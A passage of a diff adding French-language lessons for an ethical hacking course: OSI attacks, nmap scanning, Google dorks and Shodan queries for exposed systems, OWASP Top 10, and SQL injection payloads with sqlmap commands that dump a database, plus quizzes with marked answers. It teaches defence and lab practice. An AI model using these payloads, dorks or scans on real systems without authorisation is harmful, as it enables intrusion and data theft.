+          <div class="step-title">Reconnaissance (Recon)</div>
+          <div class="step-desc">Collecter le maximum d&apos;informations sur la cible sans l&apos;attaquer directement. Whois, DNS, réseaux sociaux, Shodan. Phase passive et active.</div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">2</div>
+        <div class="step-body">
+          <div class="step-title">Scanning &amp; Énumération</div>
+          <div class="step-desc">Découvrir les ports ouverts, services actifs, versions de logiciels, utilisateurs. Outils : nmap, nessus, nikto.</div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">3</div>
+        <div class="step-body">
+          <div class="step-title">Exploitation</div>
+          <div class="step-desc">Utiliser les failles trouvées pour obtenir un accès. Metasploit, exploits manuels, injections SQL, buffer overflows.</div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">4</div>
+        <div class="step-body">
+          <div class="step-title">Post-Exploitation</div>
+          <div class="step-desc">Après l&apos;accès : élévation de privilèges, mouvement latéral, persistance, exfiltration de données.</div>
+        </div>
+      </div>
+      <div class="step">
+        <div class="step-num">5</div>
+        <div class="step-body">
+          <div class="step-title">Rapport</div>
+          <div class="step-desc">Documenter toutes les failles trouvées avec leur criticité (CVSS), les preuves (screenshots), et les recommandations de correction.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="quiz-box">
+    <div class="quiz-box-title">🎯 Quiz — Fondamentaux</div>
+    <div class="quiz-box-sub">// Validation des connaissances de base</div>
+    <div class="quiz-q">
+      <div class="quiz-q-text">1. Un chercheur trouve une faille critique sur un site bancaire sans autorisation et prévient la banque. Quel type de hacker est-il ?</div>
+      <div class="quiz-opts">
+        <button class="quiz-opt" data-correct="false" data-msg="Non — un White Hat travaille toujours avec autorisation écrite préalable. Agir sans permission, même avec bonnes intentions, reste illégal.">White Hat — il a prévenu la banque</button>
+        <button class="quiz-opt" data-correct="true" data-msg="Exact ! Grey Hat = teste sans autorisation mais révèle la faille. Ses intentions sont bonnes mais la méthode reste illégale. Il risque des poursuites même s&apos;il a aidé.">Grey Hat — teste sans permission mais révèle la faille</button>
+        <button class="quiz-opt" data-correct="false" data-msg="Non — un Black Hat exploite les failles à des fins malveillantes (vol, destruction). Ici le chercheur n&apos;a pas utilisé la faille de façon malveillante.">Black Hat — il a accédé sans permission</button>
+      </div>
+      <div class="quiz-feedback" id="qfb-0-0-0"></div>
+    </div>
+    <div class="quiz-q">
+      <div class="quiz-q-text">2. Dans la triade CIA, un attaquant chiffre tes fichiers et demande une rançon (ransomware). Quel pilier est violé en premier ?</div>
+      <div class="quiz-opts">
+        <button class="quiz-opt" data-correct="false" data-msg="La confidentialité (accès non autorisé aux données) peut être violée aussi, mais le ransomware cible principalement la disponibilité.">Confidentialité — l&apos;attaquant lit tes fichiers</button>
+        <button class="quiz-opt" data-correct="false" data-msg="L&apos;intégrité concerne la modification non autorisée. Le chiffrement par ransomware impacte surtout l&apos;accès, pas uniquement l&apos;intégrité.">Intégrité — les fichiers sont modifiés</button>
+        <button class="quiz-opt" data-correct="true" data-msg="Parfait ! Le ransomware rend tes fichiers inaccessibles = violation de la Disponibilité. C&apos;est le but principal : te forcer à payer pour retrouver l&apos;accès.">Disponibilité — tu ne peux plus accéder à tes données</button>
+      </div>
+      <div class="quiz-feedback" id="qfb-0-0-1"></div>
+    </div>
+  </div>
+
+  <div class="lesson-nav">
+    <button class="nav-arrow" data-action="prev-lesson" disabled>← Précédent</button>
+    <button class="nav-arrow primary" data-action="next-lesson">Suivant →</button>
+  </div>
+</div>
+</template>
+
+<!-- tpl-l0-1: Réseaux pour hackers -->
+<template id="tpl-l0-1">
+<div class="lesson-view">
+  <div class="lh-tag" style="background:rgba(0,212,255,.1);color:#00d4ff;">Module 1 · Réseaux</div>
+  <h1 class="lh-title">Réseaux pour Hackers — TCP/IP & OSI</h1>
+  <p class="lh-intro">Comprendre les réseaux est obligatoire pour tout hacker. Chaque attaque utilise le réseau. Chaque défense repose dessus. Sans réseau, pas de hacking.</p>
+  <div class="lh-meta">
+    <div class="lh-meta-item">⏱ 35 min</div>
+    <div class="lh-meta-item">📖 Réseaux</div>
+    <div class="lh-meta-item">🎯 Débutant</div>
+    <div class="lh-meta-item">📜 CEH · OSCP · Security+</div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">🌐 Le modèle OSI — la tour Babel des réseaux</h2>
+    <p>Le modèle OSI (Open Systems Interconnection) décompose les communications réseau en <strong>7 couches</strong>. En sécurité, chaque couche a ses propres attaques et défenses.</p>
+
+    <div class="table-wrap">
+      <table class="compare-table">
+        <thead><tr><th>#</th><th>Couche</th><th>Rôle</th><th>Attaques courantes</th><th>Exemples</th></tr></thead>
+        <tbody>
+          <tr><td style="color:#ff3b3b;font-weight:700;">7</td><td>Application</td><td>Interface utilisateur</td><td>SQLi, XSS, CSRF</td><td>HTTP, DNS, SMTP</td></tr>
+          <tr><td style="color:#ff7b3b;">6</td><td>Présentation</td><td>Format des données</td><td>SSL stripping</td><td>TLS, JPEG, ASCII</td></tr>
+          <tr><td style="color:#ffb800;">5</td><td>Session</td><td>Gestion connexions</td><td>Session hijacking</td><td>NetBIOS, RPC</td></tr>
+          <tr><td style="color:#ffd700;">4</td><td>Transport</td><td>Fiabilité end-to-end</td><td>SYN Flood, port scan</td><td>TCP, UDP</td></tr>
+          <tr><td style="color:#00d4ff;">3</td><td>Réseau</td><td>Routage IP</td><td>IP spoofing, MITM</td><td>IP, ICMP, ARP</td></tr>
+          <tr><td style="color:#00ff41;">2</td><td>Liaison</td><td>Adressage MAC</td><td>ARP poisoning, VLAN hopping</td><td>Ethernet, Wi-Fi</td></tr>
+          <tr><td style="color:#b347ff;">1</td><td>Physique</td><td>Bits sur le câble</td><td>Wiretapping, jamming</td><td>Câbles, fibres</td></tr>
+        </tbody>
+      </table>
+    </div>
+
+    <div class="callout info">
+      <div class="callout-icon">💡</div>
+      <div class="callout-body">
+        <strong>Mémo OSI — "Please Do Not Throw Sausage Pizza Away"</strong>
+        <p>Physical · Data link · Network · Transport · Session · Presentation · Application. Retiens cette phrase et tu ne confondras jamais l&apos;ordre des couches en exam.</p>
+      </div>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">🤝 La poignée de main TCP (3-Way Handshake)</h2>
+    <p>TCP est le protocole de transport le plus utilisé. Avant d&apos;échanger des données, deux machines établissent une connexion en 3 étapes. Comprendre ça est essentiel pour les scans nmap et les attaques SYN Flood.</p>
+
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">TCP 3-Way Handshake</div></div>
+      <div class="term-body"><pre><code><span class="t-comment"># ÉTAPE 1 — Le client envoie SYN (je veux me connecter)</span>
+<span class="t-out">Client</span>  <span class="t-success">──SYN──&gt;</span>  <span class="t-out">Serveur</span>
+          <span class="t-comment">SYN_SEQ=100</span>
+
+<span class="t-comment"># ÉTAPE 2 — Le serveur répond SYN-ACK (OK, je suis là)</span>
+<span class="t-out">Client</span>  <span class="t-success">&lt;──SYN-ACK──</span>  <span class="t-out">Serveur</span>
+          <span class="t-comment">SYN_SEQ=200, ACK=101</span>
+
+<span class="t-comment"># ÉTAPE 3 — Le client confirme (Connexion établie !)</span>
+<span class="t-out">Client</span>  <span class="t-success">──ACK──&gt;</span>  <span class="t-out">Serveur</span>
+          <span class="t-comment">ACK=201</span>
+
+<span class="t-comment"># ══ ATTAQUE SYN FLOOD ══</span>
+<span class="t-comment"># Envoyer des millions de SYN sans jamais ACK</span>
+<span class="t-comment"># Le serveur garde des "half-open connections" en mémoire</span>
+<span class="t-comment"># Résultat : épuisement des ressources → serveur inaccessible (DDoS)</span></code></pre></div>
+    </div>
+
+    <h3 class="section-h3">Adresses IP et sous-réseaux</h3>
+    <p>Une adresse IPv4 est composée de <strong>4 octets</strong> (32 bits). La notation CIDR (ex: <code>192.168.1.0/24</code>) indique le nombre de bits du masque réseau.</p>
+
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">Cheatsheet IP</div></div>
+      <div class="term-body"><pre><code><span class="t-comment"># Plages IP privées (RFC 1918) — non routables sur Internet</span>
+10.0.0.0/8          <span class="t-comment"># 16 millions d&apos;adresses (entreprises)</span>
+172.16.0.0/12       <span class="t-comment"># 1 million d&apos;adresses</span>
+192.168.0.0/16      <span class="t-comment"># 65 535 adresses (domicile/PME)</span>
+
+<span class="t-comment"># Comprendre le CIDR</span>
+/24  = 256 adresses   (masque: 255.255.255.0)
+/25  = 128 adresses   (masque: 255.255.255.128)
+/32  = 1 seule adresse (hôte unique)
+
+<span class="t-comment"># Ports importants à connaître absolument</span>
+21   FTP     <span class="t-comment"># Transfert de fichiers (souvent non chiffré !)</span>
+22   SSH     <span class="t-comment"># Accès distant sécurisé</span>
+23   Telnet  <span class="t-comment"># Accès distant NON chiffré (dangereux !)</span>
+25   SMTP    <span class="t-comment"># Envoi d&apos;emails</span>
+53   DNS     <span class="t-comment"># Résolution de noms</span>
+80   HTTP    <span class="t-comment"># Web non chiffré</span>
+443  HTTPS   <span class="t-comment"># Web chiffré (TLS)</span>
+445  SMB     <span class="t-comment"># Partage de fichiers Windows (EternalBlue !)</span>
+3306 MySQL   <span class="t-comment"># Base de données</span>
+3389 RDP     <span class="t-comment"># Bureau à distance Windows</span></code></pre></div>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">🔍 Ton premier scan réseau avec Nmap</h2>
+    <p>Nmap (Network Mapper) est l&apos;outil de référence pour découvrir les hôtes et services sur un réseau. C&apos;est le premier outil que tout pentester utilise.</p>
+
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">nmap — commandes essentielles</div></div>
+      <div class="term-body"><pre><code><span class="t-comment"># Scan basique — découvrir les ports ouverts</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">nmap</span> <span class="t-arg">192.168.1.1</span>
+
+<span class="t-comment"># Scan des 1000 ports les plus courants avec détection OS + services</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">nmap</span> <span class="t-flag">-sV -O</span> <span class="t-arg">192.168.1.1</span>
+
+<span class="t-comment"># Scan furtif SYN (ne complète pas le 3-way handshake → moins détectable)</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">nmap</span> <span class="t-flag">-sS</span> <span class="t-arg">192.168.1.1</span>
+
+<span class="t-comment"># Scan agressif : OS + services + scripts + traceroute</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">nmap</span> <span class="t-flag">-A</span> <span class="t-arg">192.168.1.1</span>
+
+<span class="t-comment"># Scanner tout un sous-réseau</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">nmap</span> <span class="t-flag">-sn</span> <span class="t-arg">192.168.1.0/24</span>
+
+<span class="t-comment"># Scanner des ports spécifiques</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">nmap</span> <span class="t-flag">-p</span> <span class="t-arg">22,80,443,3306 192.168.1.1</span>
+
+<span class="t-comment"># Exemple de sortie :</span>
+<span class="t-out">PORT     STATE  SERVICE  VERSION
+22/tcp   open   ssh      OpenSSH 8.4
+80/tcp   open   http     Apache 2.4.51
+443/tcp  open   https    Apache 2.4.51
+3306/tcp closed mysql</span></code></pre></div>
+    </div>
+
+    <div class="callout warning">
+      <div class="callout-icon">⚠️</div>
+      <div class="callout-body">
+        <strong>Légalité du scan réseau</strong>
+        <p>Scanner un réseau sans autorisation est illégal, même si c&apos;est juste pour &quot;voir&quot;. Utilise toujours tes propres machines, un lab virtuel (VirtualBox + Metasploitable), ou des plateformes légales comme TryHackMe, HackTheBox, ou PentesterLab.</p>
+      </div>
+    </div>
+  </div>
+
+  <div class="quiz-box">
+    <div class="quiz-box-title">🎯 Quiz — Réseaux</div>
+    <div class="quiz-box-sub">// Test de compréhension réseau</div>
+    <div class="quiz-q">
+      <div class="quiz-q-text">1. Quelle commande nmap effectue un scan SYN (furtif) avec détection de version sur la cible 10.0.0.1 ?</div>
+      <div class="quiz-opts">
+        <button class="quiz-opt" data-correct="false" data-msg="-sn est le ping scan (host discovery). Il ne détecte pas les ports ni les versions. -sV serait nécessaire pour les versions.">nmap -sn -sV 10.0.0.1</button>
+        <button class="quiz-opt" data-correct="true" data-msg="Exact ! -sS = SYN scan (furtif, ne complète pas la connexion TCP). -sV = détection de version. C&apos;est la combinaison standard en pentest.">nmap -sS -sV 10.0.0.1</button>
+        <button class="quiz-opt" data-correct="false" data-msg="-sU est le scan UDP. Les scans UDP sont beaucoup plus lents et bruités. -sS est pour TCP SYN.">nmap -sU -sV 10.0.0.1</button>
+      </div>
+      <div class="quiz-feedback" id="qfb-0-1-0"></div>
+    </div>
+    <div class="quiz-q">
+      <div class="quiz-q-text">2. Un port en état &quot;filtered&quot; dans nmap signifie :</div>
+      <div class="quiz-opts">
+        <button class="quiz-opt" data-correct="false" data-msg="Un port fermé répond avec RST/ACK. Nmap sait qu&apos;il est fermé.">Le port est fermé — aucun service n&apos;écoute</button>
+        <button class="quiz-opt" data-correct="false" data-msg="Un port ouvert répond SYN-ACK. Nmap sait qu&apos;un service écoute.">Le port est ouvert — un service écoute</button>
+        <button class="quiz-opt" data-correct="true" data-msg="Correct ! &quot;Filtered&quot; signifie qu&apos;un pare-feu bloque les paquets. Nmap n&apos;obtient pas de réponse et ne peut pas déterminer l&apos;état du port. C&apos;est souvent un signe de pare-feu.">Un pare-feu bloque les paquets — état inconnu</button>
+      </div>
+      <div class="quiz-feedback" id="qfb-0-1-1"></div>
+    </div>
+  </div>
+
+  <div class="lesson-nav">
+    <button class="nav-arrow" data-action="prev-lesson">← Précédent</button>
+    <button class="nav-arrow primary" data-action="next-lesson">Suivant →</button>
+  </div>
+</div>
+</template>
+
+<!-- tpl-l1-0: Reconnaissance & OSINT -->
+<template id="tpl-l1-0">
+<div class="lesson-view">
+  <div class="lh-tag" style="background:rgba(0,255,65,.08);color:#00ff41;">Module 2 · Reconnaissance</div>
+  <h1 class="lh-title">Reconnaissance &amp; OSINT</h1>
+  <p class="lh-intro">La reconnaissance est la phase la plus importante d&apos;un pentest. 80% du succès d&apos;une attaque dépend de la qualité de l&apos;information collectée. Les meilleurs hackers passent le plus de temps ici.</p>
+  <div class="lh-meta">
+    <div class="lh-meta-item">⏱ 40 min</div>
+    <div class="lh-meta-item">📖 OSINT · Recon</div>
+    <div class="lh-meta-item">🎯 Intermédiaire</div>
+    <div class="lh-meta-item">📜 CEH · OSCP</div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">🔍 Passive vs Active Recon</h2>
+    <div class="table-wrap">
+      <table class="compare-table">
+        <thead><tr><th>Type</th><th>Description</th><th>Risque détection</th><th>Exemples</th></tr></thead>
+        <tbody>
+          <tr><td style="color:#00ff41;font-weight:700;">Passive</td><td>Collecter infos sans contacter la cible</td><td>🟢 Très faible</td><td>Google, Shodan, WHOIS, LinkedIn</td></tr>
+          <tr><td style="color:#ffb800;font-weight:700;">Active</td><td>Interagir directement avec la cible</td><td>🔴 Élevé</td><td>nmap, ping, traceroute, DNS queries</td></tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">🌐 Google Dorks — l&apos;OSINT puissant</h2>
+    <p>Les <strong>Google Dorks</strong> sont des opérateurs de recherche avancés qui permettent de trouver des informations sensibles indexées par Google. C&apos;est de la reconnaissance passive — tu n&apos;interagis qu&apos;avec Google, pas avec la cible.</p>
+
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">Google Dorks — Cheatsheet</div></div>
+      <div class="term-body"><pre><code><span class="t-comment"># Trouver des fichiers sensibles exposés</span>
+site:exemple.com filetype:pdf
+site:exemple.com filetype:xls <span class="t-str">"confidentiel"</span>
+site:exemple.com ext:sql
+site:exemple.com ext:bak  <span class="t-comment"># fichiers de sauvegarde !</span>
+
+<span class="t-comment"># Trouver des pages de login</span>
+site:exemple.com inurl:admin
+site:exemple.com inurl:login intitle:<span class="t-str">"Administrator"</span>
+site:exemple.com inurl:wp-admin  <span class="t-comment"># WordPress</span>
+
+<span class="t-comment"># Trouver des infos dans le code source</span>
+site:exemple.com intext:<span class="t-str">"password"</span>
+site:exemple.com intext:<span class="t-str">"api_key"</span>
+
+<span class="t-comment"># Caméras et objets connectés exposés</span>
+intitle:<span class="t-str">"Live View / - AXIS"</span>
+inurl:<span class="t-str">"/view/index.shtml"</span>
+
+<span class="t-comment"># Serveurs vulnérables</span>
+intitle:<span class="t-str">"Apache2 Ubuntu Default Page"</span>
+intitle:<span class="t-str">"phpMyAdmin"</span> inurl:<span class="t-str">"/phpmyadmin/"</span></code></pre></div>
+    </div>
+
+    <div class="callout warning">
+      <div class="callout-icon">⚠️</div>
+      <div class="callout-body">
+        <strong>Google Dorking = Légal en recon passive SEULEMENT</strong>
+        <p>Chercher avec des dorks est légal — Google indexe des informations publiques. <strong>Exploiter</strong> ce que tu trouves sur un site tiers sans autorisation est illégal. Utilise Google Dorks pour tester TES PROPRES systèmes ou dans le cadre d&apos;un pentest autorisé.</p>
+      </div>
+    </div>
+
+    <h3 class="section-h3">Shodan — le moteur de recherche des hackers</h3>
+    <p>Shodan indexe les <strong>appareils connectés à Internet</strong> : serveurs, caméras, routeurs, systèmes industriels (SCADA). C&apos;est l&apos;outil OSINT le plus puissant pour trouver des systèmes vulnérables.</p>
+
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">Shodan — Requêtes utiles</div></div>
+      <div class="term-body"><pre><code><span class="t-comment"># Sur shodan.io — recherches courantes</span>
+
+apache country:<span class="t-str">"BJ"</span>        <span class="t-comment"># Serveurs Apache au Bénin</span>
+port:22 country:<span class="t-str">"FR"</span>       <span class="t-comment"># SSH ouvert en France</span>
+port:3389 os:<span class="t-str">"Windows"</span>      <span class="t-comment"># RDP Windows exposé</span>
+<span class="t-str">"default password"</span>          <span class="t-comment"># Appareils avec mdp par défaut</span>
+product:<span class="t-str">"MongoDB"</span>           <span class="t-comment"># Bases MongoDB sans auth</span>
+
+<span class="t-comment"># Via l&apos;API Shodan (Python)</span>
+<span class="t-prompt">$</span> <span class="t-cmd">pip install shodan</span>
+
+<span class="t-kw">import</span> shodan
+api = shodan.<span class="t-cmd">Shodan</span>(<span class="t-str">&apos;TA_CLE_API&apos;</span>)
+results = api.search(<span class="t-str">&apos;apache country:BJ&apos;</span>)
+<span class="t-kw">for</span> result <span class="t-kw">in</span> results[<span class="t-str">&apos;matches&apos;</span>]:
+    <span class="t-kw">print</span>(result[<span class="t-str">&apos;ip_str&apos;</span>], result[<span class="t-str">&apos;port&apos;</span>])</code></pre></div>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">📋 Outils OSINT essentiels</h2>
+    <div class="features-grid">
+      <div class="feature-card">
+        <div class="feat-icon">🔎</div>
+        <div>
+          <div class="feat-title">theHarvester</div>
+          <div class="feat-desc">Récolte emails, sous-domaines, IPs depuis Google, Bing, LinkedIn, Shodan automatiquement.</div>
+        </div>
+      </div>
+      <div class="feature-card">
+        <div class="feat-icon">🌍</div>
+        <div>
+          <div class="feat-title">Maltego</div>
+          <div class="feat-desc">Visualise les relations entre entités (personnes, domaines, IPs). Outil graphique OSINT très puissant.</div>
+        </div>
+      </div>
+      <div class="feature-card">
+        <div class="feat-icon">📂</div>
+        <div>
+          <div class="feat-title">WHOIS &amp; DNS</div>
+          <div class="feat-desc">Trouve le propriétaire d&apos;un domaine, les serveurs DNS, les enregistrements MX, TXT (SPF, DKIM).</div>
+        </div>
+      </div>
+      <div class="feature-card">
+        <div class="feat-icon">📸</div>
+        <div>
+          <div class="feat-title">Wayback Machine</div>
+          <div class="feat-desc">Voir les anciennes versions d&apos;un site. Trouver des fichiers/pages supprimés mais toujours accessibles.</div>
+        </div>
+      </div>
+    </div>
+
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">theHarvester + DNS Recon</div></div>
+      <div class="term-body"><pre><code><span class="t-comment"># theHarvester — collecter emails et sous-domaines</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">theHarvester</span> <span class="t-flag">-d</span> <span class="t-arg">exemple.com</span> <span class="t-flag">-b</span> <span class="t-arg">google,linkedin,shodan</span>
+
+<span class="t-out">[*] Searching Google...
+[*] Emails found: 3
+    admin@exemple.com
+    contact@exemple.com
+    support@exemple.com
+[*] Hosts found: 5
+    mail.exemple.com: 185.x.x.x
+    www.exemple.com:  185.x.x.x
+    vpn.exemple.com:  185.x.x.x</span>
+
+<span class="t-comment"># Enumération DNS avec dnsrecon</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">dnsrecon</span> <span class="t-flag">-d</span> <span class="t-arg">exemple.com</span> <span class="t-flag">-t</span> <span class="t-arg">std,brt</span>
+
+<span class="t-comment"># WHOIS rapide</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">whois</span> <span class="t-arg">exemple.com</span>
+
+<span class="t-comment"># Trouver les sous-domaines avec amass</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">amass enum</span> <span class="t-flag">-d</span> <span class="t-arg">exemple.com</span></code></pre></div>
+    </div>
+  </div>
+
+  <div class="quiz-box">
+    <div class="quiz-box-title">🎯 Quiz — OSINT &amp; Recon</div>
+    <div class="quiz-box-sub">// Valide ta compréhension de la reconnaissance</div>
+    <div class="quiz-q">
+      <div class="quiz-q-text">1. Tu veux trouver tous les fichiers PDF publics d&apos;une entreprise via Google sans la contacter. Quel dork utilises-tu ?</div>
+      <div class="quiz-opts">
+        <button class="quiz-opt" data-correct="false" data-msg="inurl cherche dans l&apos;URL, pas dans le type de fichier. inurl:pdf trouverait des pages dont l&apos;URL contient pdf, pas forcément des fichiers PDF.">site:entreprise.com inurl:pdf</button>
+        <button class="quiz-opt" data-correct="true" data-msg="Parfait ! filetype:pdf (ou ext:pdf) est l&apos;opérateur correct pour chercher des fichiers d&apos;un type spécifique. C&apos;est de la recon passive — tu n&apos;interagis qu&apos;avec Google.">site:entreprise.com filetype:pdf</button>
+        <button class="quiz-opt" data-correct="false" data-msg="intitle cherche dans le titre HTML de la page, pas dans le type de fichier.">site:entreprise.com intitle:pdf</button>
+      </div>
+      <div class="quiz-feedback" id="qfb-1-0-0"></div>
+    </div>
+  </div>
+
+  <div class="lesson-nav">
+    <button class="nav-arrow" data-action="prev-lesson">← Précédent</button>
+    <button class="nav-arrow primary" data-action="next-lesson">Suivant →</button>
+  </div>
+</div>
+</template>
+
+<!-- tpl-l2-0: Hacking Web / OWASP -->
+<template id="tpl-l2-0">
+<div class="lesson-view">
+  <div class="lh-tag" style="background:rgba(255,59,59,.1);color:#ff3b3b;">Module 3 · Hacking Web</div>
+  <h1 class="lh-title">OWASP Top 10 &amp; Injections SQL</h1>
+  <p class="lh-intro">90% des applications web ont des vulnérabilités critiques. L&apos;OWASP Top 10 recense les plus dangereuses. Maîtriser SQLi et XSS est obligatoire pour tout pentester web.</p>
+  <div class="lh-meta">
+    <div class="lh-meta-item">⏱ 50 min</div>
+    <div class="lh-meta-item">📖 Web Security</div>
+    <div class="lh-meta-item">🎯 Intermédiaire</div>
+    <div class="lh-meta-item">📜 CEH · OSCP · BSCP</div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">🔟 OWASP Top 10 — 2023</h2>
+    <div class="table-wrap">
+      <table class="compare-table">
+        <thead><tr><th>#</th><th>Vulnérabilité</th><th>Impact</th><th>Exemple</th></tr></thead>
+        <tbody>
+          <tr><td style="color:#ff3b3b;font-weight:700;">A01</td><td>Broken Access Control</td><td>Critique</td><td>Accéder au profil d&apos;un autre utilisateur en changeant l&apos;ID dans l&apos;URL</td></tr>
+          <tr><td style="color:#ff3b3b;font-weight:700;">A02</td><td>Cryptographic Failures</td><td>Critique</td><td>Mots de passe MD5, données sensibles non chiffrées</td></tr>
+          <tr><td style="color:#ff3b3b;font-weight:700;">A03</td><td>Injection (SQLi, XSS…)</td><td>Critique</td><td>SQL injection pour contourner l&apos;auth ou voler la BDD</td></tr>
+          <tr><td style="color:#ffb800;font-weight:700;">A04</td><td>Insecure Design</td><td>Élevé</td><td>Pas de limitation tentatives de login → brute force</td></tr>
+          <tr><td style="color:#ffb800;font-weight:700;">A05</td><td>Security Misconfiguration</td><td>Élevé</td><td>phpMyAdmin exposé, répertoires listables, erreurs verbose</td></tr>
+          <tr><td style="color:#ffb800;font-weight:700;">A06</td><td>Vulnerable Components</td><td>Élevé</td><td>WordPress 3.x avec plugins obsolètes</td></tr>
+          <tr><td style="color:#00d4ff;font-weight:700;">A07</td><td>Auth Failures</td><td>Élevé</td><td>Session tokens prévisibles, pas de MFA</td></tr>
+          <tr><td style="color:#00d4ff;font-weight:700;">A08</td><td>Software &amp; Data Integrity</td><td>Élevé</td><td>Dépendances npm malveillantes, CI/CD non sécurisé</td></tr>
+          <tr><td style="color:#00ff41;font-weight:700;">A09</td><td>Logging Failures</td><td>Moyen</td><td>Pas de logs des connexions échouées → attaques invisibles</td></tr>
+          <tr><td style="color:#00ff41;font-weight:700;">A10</td><td>SSRF</td><td>Moyen</td><td>Forcer le serveur à faire des requêtes internes</td></tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">💉 SQL Injection — la reine des vulnérabilités web</h2>
+    <p>L&apos;injection SQL est l&apos;une des vulnérabilités les plus anciennes et encore les plus répandues. Elle permet à un attaquant d&apos;injecter du code SQL dans une requête pour manipuler la base de données.</p>
+
+    <div class="callout amber">
+      <div class="callout-icon">🎯</div>
+      <div class="callout-body">
+        <strong>Comment ça marche — l&apos;analogie du formulaire</strong>
+        <p>Imagine un guichetier de banque qui cherche ton compte en demandant ton nom. Tu lui dis <strong>Robert&apos; OR &apos;1&apos;=&apos;1</strong>. S&apos;il ne filtre pas ta réponse avant de chercher, il va chercher TOUS les comptes (car 1=1 est toujours vrai). C&apos;est exactement ce que fait une SQLi.</p>
+      </div>
+    </div>
+
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">SQL Injection — de la théorie à la pratique</div></div>
+      <div class="term-body"><pre><code><span class="t-comment">══ REQUÊTE NORMALE (code vulnérable) ══</span>
+<span class="t-kw">SELECT</span> * <span class="t-kw">FROM</span> users
+<span class="t-kw">WHERE</span> username = <span class="t-str">&apos;alice&apos;</span>
+  <span class="t-kw">AND</span> password = <span class="t-str">&apos;monmotdepasse&apos;</span>;
+
+<span class="t-comment">══ ATTAQUE : USERNAME = admin&apos;-- ══</span>
+<span class="t-comment"># Le -- en SQL = commentaire, ignore tout ce qui suit</span>
+<span class="t-kw">SELECT</span> * <span class="t-kw">FROM</span> users
+<span class="t-kw">WHERE</span> username = <span class="t-str">&apos;admin&apos;</span><span class="t-err">--</span><span class="t-comment">&apos; AND password = &apos;nimportequoi&apos;;</span>
+<span class="t-comment"># Résultat : connecté en tant qu&apos;admin sans connaître le mdp !</span>
+
+<span class="t-comment">══ ATTAQUE UNION — extraire des données ══</span>
+<span class="t-str">&apos; UNION SELECT username, password, 1 FROM users--</span>
+<span class="t-comment"># Permet d&apos;ajouter une requête et d&apos;afficher n&apos;importe quelle table</span>
+
+<span class="t-comment">══ sqlmap — automatisation des SQLi ══</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">sqlmap</span> <span class="t-flag">-u</span> <span class="t-str">&quot;http://target.lab/login.php?id=1&quot;</span> <span class="t-flag">--dbs</span>
+<span class="t-out">[*] Databases found:
+    information_schema
+    wordpress_db
+    users_db</span>
+
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">sqlmap</span> <span class="t-flag">-u</span> <span class="t-str">&quot;http://target.lab/login.php?id=1&quot;</span> <span class="t-flag">-D</span> <span class="t-arg">users_db</span> <span class="t-flag">--tables</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">sqlmap</span> <span class="t-flag">-u</span> <span class="t-str">&quot;http://target.lab/login.php?id=1&quot;</span> <span class="t-flag">-D</span> <span class="t-arg">users_db</span> <span class="t-flag">-T</span> <span class="t-arg">accounts</span> <span class="t-flag">--dump</span></code></pre></div>
+    </div>
+
+    <h3 class="section-h3">Prévention SQLi — le code sécurisé</h3>
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">Code vulnérable vs Code sécurisé (PHP)</div></div>
+      <div class="term-body"><pre><code><span class="t-comment">❌ CODE VULNÉRABLE — NE JAMAIS FAIRE</span>
+<span class="t-kw">$query</span> = <span class="t-str">&quot;SELECT * FROM users WHERE user=&apos;&quot;</span>
+       . <span class="t-kw">$_POST</span>[<span class="t-str">&apos;username&apos;</span>] . <span class="t-str">&quot;&apos;&quot;</span>;
+<span class="t-comment"># $_POST[&apos;username&apos;] n&apos;est PAS filtré = SQLi possible</span>
+
+<span class="t-comment">✅ CODE SÉCURISÉ — Requêtes préparées (PDO)</span>
+<span class="t-kw">$stmt</span> = <span class="t-kw">$pdo</span>-&gt;prepare(
+  <span class="t-str">&quot;SELECT * FROM users WHERE username = ? AND password = ?&quot;</span>
+);
+<span class="t-kw">$stmt</span>-&gt;execute([<span class="t-kw">$_POST</span>[<span class="t-str">&apos;username&apos;</span>], <span class="t-kw">$_POST</span>[<span class="t-str">&apos;password&apos;</span>]]);
